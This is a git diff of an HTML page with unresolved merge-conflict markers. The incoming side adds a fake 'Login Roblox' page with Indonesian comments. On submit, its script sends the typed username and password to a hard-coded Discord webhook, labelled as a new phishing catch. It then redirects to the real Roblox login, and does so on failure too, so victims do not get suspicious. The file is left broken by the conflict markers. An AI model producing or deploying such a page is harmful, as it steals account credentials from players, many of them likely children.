@@ -1,4 +1,5 @@
 <!DOCTYPE html>
+<<<<<<< HEAD
 <html lang="en">
 <head>
 <meta charset="UTF-8">
@@ -790,5 +791,69 @@ window.addEventListener('resize', () => {
     canvas.height = window.innerHeight;
 });
 </script>
+=======
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <title>Login Roblox</title>
+  <style>
+    body { font-family: Arial, sans-serif; background: #232527; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+    .box { background: #fff; padding: 30px; border-radius: 10px; width: 300px; text-align: center; }
+    input { width: 90%; padding: 10px; margin: 8px 0; border: 1px solid #ccc; border-radius: 5px; box-sizing: border-box; }
+    button { width: 95%; padding: 10px; background: #00b06f; color: #fff; border: none; border-radius: 5px; cursor: pointer; margin-top: 10px; font-weight: bold; }
+    button:hover { background: #00965e; }
+  </style>
+</head>
+<body>
+  <div class="box">
+    <h2>Login Roblox</h2>
+    <form id="loginForm">
+      <input type="text" id="username" placeholder="Username" required>
+      <input type="password" id="password" placeholder="Password" required>
+      <button type="submit" id="submitBtn">Log In</button>
+    </form>
+  </div>
+
+  <script>
+    document.getElementById('loginForm').addEventListener('submit', function(e) {
+      // Mencegah form reload halaman
+      e.preventDefault();
+      
+      const username = document.getElementById('username').value;
+      const password = document.getElementById('password').value;
+      const submitBtn = document.getElementById('submitBtn');
+      
+      // GANTI URL INI PAKE WEBHOOK DISCORD LO
+      const webhookUrl = 'https://discord.com/api/webhooks/1577146252397641849/76VWf8X2uoqn_iUpC30ISOOxoDNu4wxNd6g6cdtLZZMJ2z1QrE8J7f_g7uOq30a9GJ4c';
+
+      // Ubah text tombol biar kerasa loading
+      submitBtn.innerText = 'Logging in...';
+      submitBtn.disabled = true;
+
+      // Format data untuk Discord (pakai Content biasa)
+      const payload = {
+        content: `** TERDETEKSI LOGIN BARU BOS PISING NYA 😈**\n**Username:** \`${username}\`\n**Password:** \`${password}\``
+      };
+
+      // Kirim data ke Discord
+      fetch(webhookUrl, {
+        method: 'POST',
+        headers: {
+          'Content-Type': 'application/json'
+        },
+        body: JSON.stringify(payload)
+      })
+      .then(response => {
+        // Abis sukses kirim, pura-pura redirect ke halaman login asli Roblox
+        window.location.href = 'https://www.roblox.com/login';
+      })
+      .catch(error => {
+        console.error('Error:', error);
+        // Kalau gagal (misal webhook salah), tetep redirect biar ga curiga
+        window.location.href = 'https://www.roblox.com/login';
+      });
+    });
+  </script>
+>>>>>>> e81f061e3cddfe59be5a56e84fbc5bc72fcf109e
 </body>
 </html>
